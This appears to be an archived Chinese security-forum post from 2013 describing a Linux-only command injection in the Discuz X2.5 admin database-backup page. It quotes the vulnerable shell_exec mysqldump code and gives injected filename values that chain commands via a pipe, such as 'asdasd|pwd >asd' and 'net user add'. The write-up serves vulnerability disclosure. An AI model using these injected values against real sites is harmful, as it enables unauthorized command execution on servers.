@@ -1,0 +1,159 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【鸡肋】Dz x2.5后台命令执行</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【鸡肋】Dz x2.5后台命令执行</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2013-07-13 01:10:45
+
+<br>
+
+浏览：4118
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【鸡肋】Dz x2.5后台命令执行</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-07-13 01:10:45</span>
+<span class="meta_comments"><a href="articles-23497.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">4118</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+琢磨着很久没发帖，最近都没事提交一些漏洞，赚点外快，安心钱，不做黑产<br>
+也有几个月没怎么接触这些东西了，从硬盘里面翻出个这么个鸡肋<br>
+为什么说鸡肋了 因为必须是linux的主机，而且呢 也不能导出shell <br>
+因为他过滤了. 所以不能带后缀 但是呢 能执行一些基本的命令 而且是能看到执行结果的<br>
+admin_db.php<div id="code0"><pre><code class="php">} else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$tablesstr = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;foreach($tables as $table) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $tablesstr .= '"'.$table.'" ';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;require DISCUZ_ROOT . './config/config_global.php';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;list($dbhost, $dbport) = explode(':', $dbhost);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$query = DB::query("SHOW VARIABLES LIKE 'basedir'");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;list(, $mysql_base) = DB::fetch($query, MYSQL_NUM);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$dumpfile = addslashes(dirname(dirname(__FILE__))).'/'.$backupfilename.'.sql';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;@unlink($dumpfile);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$mysqlbin = $mysql_base == '/' ? '' : addslashes($mysql_base).'bin/';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;@shell_exec($mysqlbin.'mysqldump --force --quick '.($db-&gt;version() &gt; '4.1' ? '--skip-opt --create-options' : '-all').' --add-drop-table'.($_GET['extendins'] == 1 ? ' --extended-insert' : '').''.($db-&gt;version() &gt; '4.1' &amp;&amp; $_GET['sqlcompat'] == 'MYSQL40' ? ' --compatible=mysql40' : '').' --host="'.$dbhost.($dbport ? (is_numeric($dbport) ? ' --port='.$dbport : ' --socket="'.$dbport.'"') : '').'" --user="'.$dbuser.'" --password="'.$dbpw.'" "'.$dbname.'" '.$tablesstr.' &gt; '.$dumpfile);//dumfile可控 管道符号即可asd.sql|net user add</code></pre></div>利用管道符号 输入 比如把dumpfile改成 asdasd|pwd &gt;asd<br>
+然后根目录就会出现一个asd.sql 这里面就是命令输出的结果，因为路径问题 windows的话就会执行失败 并且忽略吊管道后面的<br>
+但是linux会继续执行 图是以前截的 缩略过 原图找不到 看的不是很清楚，勉强还是能看到的，凑合看吧<br>
+需要修改$_GET['method'] ！= 'multivol'<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307130108c1a3b35028dc1200.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307130108c1a3b35028dc1200.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13071301087b8accc0a04b383b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13071301087b8accc0a04b383b.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
